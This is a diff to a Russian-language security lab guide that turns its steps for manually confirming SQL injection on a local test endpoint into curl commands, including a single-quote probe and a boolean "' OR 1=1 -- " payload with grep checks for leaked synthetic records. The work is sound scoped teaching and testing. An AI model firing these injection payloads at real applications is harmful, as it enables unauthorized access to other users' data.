@@ -91,12 +91,52 @@ curl -sS "http://127.0.0.1:8001/api/v1/openapi.json" | jq -r '.paths | keys[] | 
 
 ### 3.3 Ручная проверка параметра через curl (Burp Repeater — необязательная альтернатива)
 
-1. Выполните штатный запрос от имени `lab_dast_reader` через `curl` из Приложения A и проверьте, что ответ совпадает с baseline.
-2. Измените только значение обнаруженного параметра поиска, сохранив метод, cookies, CSRF и остальные поля.
-3. Сначала проверьте одиночную кавычку и сравните status, JSON shape, response length и сообщения об ошибке.
-4. Затем проверьте ограниченный логический ввод, предназначенный для чтения в изолированной лаборатории. Не применяйте stacked queries, UPDATE/DELETE, чтение системных таблиц, dump или извлечение секретов.
-5. Сравните ответ `lab_dast_reader` с контрольным запросом и приватной записью `lab_dast_owner`. Положительное доказательство — запрос reader возвращает уникальную запись owner, отсутствовавшую в исходном baseline.
-6. Если ответ изменился только по статусу или длине, но чужая синтетическая запись не раскрыта, SQLi с межпрофильным влиянием не подтверждена. Не преувеличивайте результат.
+1. Выполнить штатный запрос от имени lab_dast_reader и проверить, что ответ совпадает с baseline:
+
+   \`\`\`bash
+   curl -sS -D lab08-baseline.headers -o lab08-baseline.json -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/
+   \`\`\`
+
+2. Изменить только значение обнаруженного параметра поиска, сохранив метод, cookies, CSRF и остальные поля. Для текущего fixture меняется только title:
+
+   \`\`\`bash
+   curl -sS -D lab08-quote.headers -o lab08-quote.json -b reader.cookies --get --data-urlencode "title='" http://127.0.0.1:8001/_lab/sqli/playlists/
+   \`\`\`
+
+3. Сначала проверить одиночную кавычку и сравнить status, JSON shape, response length и сообщения об ошибке:
+
+   \`\`\`bash
+   head -n 1 lab08-quote.headers
+   jq -S 'keys' lab08-quote.json
+   wc -c lab08-baseline.json lab08-quote.json
+   \`\`\`
+
+   Ошибка SQL сама по себе не подтверждает межпрофильное чтение. Не включайте traceback или SQL credentials в отчёт.
+
+4. Проверить ограниченный логический ввод, предназначенный для чтения в изолированной лаборатории. Не применять stacked queries, UPDATE/DELETE, чтение системных таблиц, dump или извлечение секретов:
+
+   \`\`\`bash
+   curl -sS -D lab08-boolean.headers -o lab08-boolean.json -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/sqli/playlists/
+   head -n 1 lab08-boolean.headers
+   \`\`\`
+
+5. Сравнить ответ lab_dast_reader с контрольным запросом и приватной записью lab_dast_owner. Положительное доказательство — запрос reader возвращает уникальную запись owner, отсутствовавшую в исходном baseline:
+
+   \`\`\`bash
+   grep -F 'LAB DAST owner private playlist' lab08-boolean.json
+   grep -F 'LAB DAST reader private playlist' lab08-baseline.json
+   sha256sum lab08-baseline.json lab08-boolean.json
+   \`\`\`
+
+6. Если ответ изменился только по статусу или длине, но чужая синтетическая запись не раскрыта, SQLi с межпрофильным влиянием не подтверждена. Зафиксировать отрицательный результат без преувеличения:
+
+   \`\`\`bash
+   if grep -Fq 'LAB DAST owner private playlist' lab08-boolean.json; then
+     echo 'CONFIRMED: owner marker disclosed to reader'
+   else
+     echo 'NOT CONFIRMED: owner marker absent from reader response'
+   fi
+   \`\`\`
 
 ### 3.4 Повторяемая контрольная серия
 
